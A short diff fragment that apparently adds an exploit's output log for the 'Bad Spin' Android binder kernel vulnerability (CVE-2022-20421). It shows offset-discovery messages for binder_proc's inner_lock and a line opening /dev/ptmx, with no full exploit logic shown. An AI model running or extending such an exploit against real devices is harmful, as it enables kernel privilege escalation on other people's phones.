@@ -1,0 +1,8 @@
+==========================================
+Bad Spin Exploit (CVE-2022-20421) by 0xkol
+==========================================
+[x] Looking for binder_proc's inner_lock offset
+[x] Using static binder_proc inner_lock offset: 544
+[x] Found binder_proc's inner_lock offset: 544 (vuln_fd 68)
+
+SYSCHK(open("/dev/ptmx", O_RDWR | O_NONBLOCK))
